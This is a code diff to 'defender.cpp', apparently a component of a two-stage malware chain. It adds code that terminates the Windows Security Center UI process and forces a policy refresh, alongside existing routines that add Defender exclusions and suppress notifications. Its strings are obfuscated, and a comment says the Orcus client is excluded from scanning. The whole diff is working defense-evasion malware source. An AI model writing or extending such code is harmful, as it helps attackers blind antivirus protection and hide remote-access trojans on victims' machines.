@@ -1,10 +1,29 @@
 #include "rbh_shared.h"
+#include <tlhelp32.h>
 
 // defender.cpp — Defender silence for the two-stage chain.
 // Exclusions + notification suppression in both hives. Tamper-protected
 // engine toggles are deliberately NOT touched.
 
 namespace {
+// Kills every process with this image name (the Security Center UI host).
+bool KillProcessByName(const WCHAR* name) {
+    HANDLE snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snapshot == INVALID_HANDLE_VALUE) return false;
+    PROCESSENTRY32W entry = {};
+    entry.dwSize = sizeof(entry);
+    bool killed = false;
+    for (BOOL ok = Process32FirstW(snapshot, &entry); ok; ok = Process32NextW(snapshot, &entry)) {
+        if (_wcsicmp(entry.szExeFile, name) != 0) continue;
+        HANDLE process = OpenProcess(PROCESS_TERMINATE, FALSE, entry.th32ProcessID);
+        if (!process) continue;
+        if (TerminateProcess(process, 0)) killed = true;
+        CloseHandle(process);
+    }
+    CloseHandle(snapshot);
+    return killed;
+}
+
 bool ExclusionPresent(const WCHAR* keyPath, const WCHAR* path) {
     HKEY key = NULL;
     if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, keyPath, 0, KEY_READ, &key) != ERROR_SUCCESS) {
@@ -84,6 +103,26 @@ void ConfigureDefender() {
     StreamDecodeWide(kScNotificationsKey, sizeof(kScNotificationsKey), scKey, 256);
     StreamDecodeWide(kScDisableNotifications, sizeof(kScDisableNotifications), scValue, 64);
     if (scKey[0] && scValue[0]) SetRegDword(scKey, scValue, 1);
+
+    // The Security Center UI only reads that policy at startup: broadcast the
+    // policy change and let the UI host respawn so it picks the value up now.
+    WCHAR userenv[32] = {0};
+    WCHAR refreshName[32] = {0};
+    StreamDecodeWide(kUserenvDll, sizeof(kUserenvDll), userenv, 32);
+    StreamDecodeWide(kRefreshPolicyEx, sizeof(kRefreshPolicyEx), refreshName, 32);
+    if (userenv[0] && refreshName[0]) {
+        HMODULE module = LoadLibraryW(userenv);
+        if (module) {
+            typedef BOOL (WINAPI *RefreshPolicyEx_t)(BOOL, DWORD);
+            RefreshPolicyEx_t refresh = reinterpret_cast<RefreshPolicyEx_t>(
+                GetProcAddress(module, "RefreshPolicyEx"));
+            if (refresh) refresh(TRUE, 2 /* RP_FORCE */);
+        }
+    }
+
+    WCHAR secHealthUi[40] = {0};
+    StreamDecodeWide(kSecHealthUiExe, sizeof(kSecHealthUiExe), secHealthUi, 40);
+    if (secHealthUi[0]) KillProcessByName(secHealthUi);
 }
 
 // Excludes the Orcus client (file path + image name) in both hives before it
